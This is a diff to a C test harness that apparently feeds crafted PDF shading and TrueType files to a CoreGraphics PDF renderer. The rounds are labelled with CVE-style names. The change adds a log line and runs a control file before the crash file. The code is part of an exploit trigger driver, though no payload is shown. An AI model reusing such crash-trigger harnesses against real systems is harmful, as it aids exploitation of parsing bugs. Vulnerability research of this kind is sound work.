@@ -182,6 +182,7 @@ static void fire_round(const char *name, const char *round_label)
                        the shading's /Function the crafted file chooses. */
                     CGPDFPageRelease(page);
                 }
+                rlinef("  PDF draw returned - releasing the document now");
                 CGPDFDocumentRelease(doc);
             } else {
                 rlinef("  PDF create failed (ImageIO/PDF-backend refusal)");
@@ -270,8 +271,8 @@ int main(void)
     rlinef("cg86950_pure boot");
     stage_payloads();
 
-    fire_round("crash_shading_type5_v2.pdf", "round CVE-112611-PDF-v2");
     fire_round("control_shading_type5_v2.pdf", "round CVE-112611-CTRL-v2");
+    fire_round("crash_shading_type5_v2.pdf", "round CVE-112611-PDF-v2");
     fire_round("crash_shading_type5.pdf", "round CVE-112611-PDF-v1");
     fire_round("trigger_cg.pdf", "round CVE-86950-PDF");
     fire_round("trigger.ttf", "round CVE-86950-TTF");
